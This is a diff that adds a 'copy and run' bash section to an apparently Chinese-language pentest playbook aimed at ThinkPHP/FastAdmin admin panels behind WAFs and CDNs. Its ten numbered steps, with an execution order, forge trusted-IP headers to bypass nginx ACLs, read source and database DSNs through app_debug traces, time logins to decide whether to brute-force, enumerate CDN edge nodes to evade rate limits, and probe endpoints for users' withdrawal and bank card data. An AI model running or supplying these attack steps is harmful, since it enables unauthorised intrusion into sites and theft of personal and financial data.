@@ -92,6 +92,99 @@ tags: [pentest, waf, cdn, admin-panel, thinkphp, fastadmin, triage]
 - **源站 IP 找不到就停。** CT 子域、被动 DNS（CIRCL/Mnemonic）、`origin/direct/server/admin` 子域爆破、同 ASN 的 /24 默认 vhost 扫描、CDN 未知 Host 全空后，结论就是“经 CDN 解不了域名授权锁”；转投后台可达的副本，不要无限扩。
 - **一次性密码脚本按 BASE/OUT 环境变量参数化，挂到探活 cron。** 同一份 FastAdmin 登录机加 `BASE=`/`OUT=` 入口就能在老站/镜像之间切换；放进“恢复监控（探活 200 才跑）+ 一次性标记”的脚本，机器一回来自动开打，且永远不会把 5 次预算发给死机。
 
+## 可直接复制跑的命令
+
+```bash
+# ── 0) 建响应长度表（判层基线，先跑这一发再谈别的）──
+T='<TARGET>'; U="https://$T"
+for p in / /admin /admin.php /admin/ /master.php /index.php /api/admin/auth/login; do
+  printf '%-26s ' "$p"
+  curl -sk -o /tmp/b -w '%{http_code} %{size_download}B %{time_total}s' "$U$p"
+  echo " | $(head -c 80 /tmp/b | tr -d '\n' | tr -cd '[:print:]')"
+done
+#   146/548B=nginx ACL 页  ~21KB=框架 trace  ~27KB=WAF 挑战  ~34KB=正常登录页
+#   TP 的 404 伪装成 nginx 默认页时看 Set-Cookie：应用回带、nginx 不带
+
+# ── 1) 多地区探活（分清"死机"与"只封我这一口"）──
+#   三个不同出口各打一发：全球 timeout = 死机换算路；只有本出口 403 = 换出口继续
+
+# ── 2) 公开配置端点 dump（一次拿全线路/桶名/客服平台）──
+for p in /api/get_setting /api/config/all /api/admin/public-config \
+         /index.php?s=config/all /api/index/get_setting; do
+  echo "=== $p ==="; curl -sk "$U$p" | head -c 3000; echo
+done
+#   line_list/image_domain/notify_domain/hot_file/service_url 每条都是独立通道
+
+# ── 3) 入口文件名枚举（403 vs 404 就是证据）──
+for f in index.php admin.php master.php manage.php system.php; do
+  printf '%-14s %s\n' "$f" "$(curl -sk -o /dev/null -w '%{http_code}' "$U/$f")"
+done
+
+# ── 4) 可信 IP 头迭代（一个请求只改一个头，看长度变化）──
+for h in True-Client-IP X-Real-IP Client-IP X-Forwarded-For CF-Connecting-IP X-Originating-IP Forwarded; do
+  printf '%-20s ' "$h"
+  curl -sk -o /tmp/b -w '%{http_code} %{size_download}B' -H "$h: 127.0.0.1" "$U/admin.php"
+  echo " | $(head -c 60 /tmp/b | tr -d '\n')"
+done
+#   响应体从 ACL 页变大到应用 trace = 那就是 nginx 的 real_ip_header
+
+# ── 5) ThinkPHP app_debug 源码读取原语 ──
+curl -sk "$U/admin.php/index/detail?id=abc" -H 'Accept: application/json' \
+  | python3 -c 'import json,sys; d=json.load(sys.stdin); [print(x) for x in (d.get("traces") or [{}])[0].get("source",{}).get("source",[])]' 2>/dev/null
+#   类型错误回出错行上下约 19 行源码 + 绝对路径 + 完整 DSN
+#   换触发参数（给 (string) 转换点传数组 username[]=a）把错误点往后推，一段段读整个方法
+#   JSON 里的 tables 字段 = $_SERVER（含 DOCUMENT_ROOT / REMOTE_ADDR）
+
+# ── 6) 统一文案闸门：先计时判据，再决定爆不爆 ──
+timing() {
+  for i in $(seq 1 10); do
+    curl -sk -o /dev/null -w '%{time_total}\n' -X POST "$U/api/admin/auth/login" \
+      -H 'Content-Type: application/json' -d "{\"username\":\"$1\",\"password\":\"x\"}"
+  done | sort -n | awk -v n="$1" '{a[NR]=$1} END{printf "%-10s min=%.3f med=%.3f\n", n, a[1], a[int(NR/2)+1]}'
+}
+timing admin
+timing "zz9q8x7$RANDOM"
+#   差异 <10ms（实测 0.313 vs 0.314）⇒ 口令没进哈希校验，字典零收益，立即停
+#   别用"文案是否统一"判断——二开代码常把错密码也统一成"暂无权限"
+
+# ── 7) 会员 token 三态扫描（401 未认证 / 403 权限 / 200 漏注解）──
+TOK='Bearer <member_token>'
+for p in /system/dict/data/type/sys_user_sex /system/post/optionselect /system/menu/treeselect \
+         /system/user/list /monitor/online/list /monitor/cache/getKeys/sys_config; do
+  printf '%-46s %s\n' "$p" "$(curl -sk -o /dev/null -w '%{http_code}' -H "Authorization: $TOK" "$U$p")"
+done
+#   200 = 漏注解可读（字典/岗位/菜单常 200，只值情报）；403 = @PreAuthorize；401 = 未认证
+
+# ── 8) DNS ECS 扩边缘节点（绕单节点配额，本机解析器只给 2 个时必用）──
+: > /tmp/edges.txt
+for isp in 1.2.3 58.14 61.128 110.6 218.200 221.176 36.152 42.48; do
+  curl -s "https://dns.google/resolve?name=$T&type=A&edns_client_subnet=$isp.0.0/16" \
+    | python3 -c 'import json,sys; d=json.load(sys.stdin); [print(a["data"]) for a in (d.get("Answer") or []) if a.get("type")==1]' 2>/dev/null
+done | sort -u > /tmp/edges.txt
+wc -l < /tmp/edges.txt
+#   逐节点钉：curl -k --resolve "$T:443:$e" -o /tmp/b -w '%{http_code}' "https://$T/api/admin/auth/login"
+#   回 000（超时）= 节点不存在或被墙，不算一次尝试；每节点单发、60s 一发
+
+# ── 9) 方法 A/B（GET 全通不代表 POST 通，反之亦然）──
+for m in GET POST; do
+  printf '%-5s ' "$m"
+  curl -sk -o /tmp/b -w '%{http_code} %{size_download}B' -X $m "$U/api/admin/auth/login" \
+    -H 'Content-Type: application/json' -d '{"username":"zz9q","password":"x"}'
+  echo " | $(head -c 70 /tmp/b | tr -d '\n')"
+done
+#   byteshield 边缘 POST 回 502；网宿边缘同一发回业务 JSON「账号或密码错误」⇒ 只有后者能上量
+#   分类分支必须先 json.loads 再匹配中文——'账号或密码错误' in r.text 在 \uXXXX 序列化下永远 False
+
+# ── 10) 同源副本数据完整度抽样（决定把预算投哪台）──
+for ep in recharge_list withdrawal_list transfer_list price_log lower_user authinfo bankcardinfo; do
+  printf '%-18s ' "$ep"
+  curl -sk -H "Authorization: $TOK" "$U/api/user/$ep?page=1&limit=2" | head -c 120; echo
+done
+#   code:1 全空但 authinfo/bankcardinfo 正常 ⇒ 残缺副本（只导了用户表），后台拿下也只有用户表
+```
+
+**执行顺序**：0 → 2 → 3 → 4 → 6 →（6 判定可爆才进）→ 7 → 8 → 9 → 10。第 1 步只在「全路径 timeout」或「只有本出口 403」时跑。第 5 步只在 `app_debug` 开着时跑。
+
 ## References
 
 - `references/thinkphp-fastadmin-gate-signatures.md` — TP5/FastAdmin 各闸门的响应指纹、参数、判定顺序与锁机制。
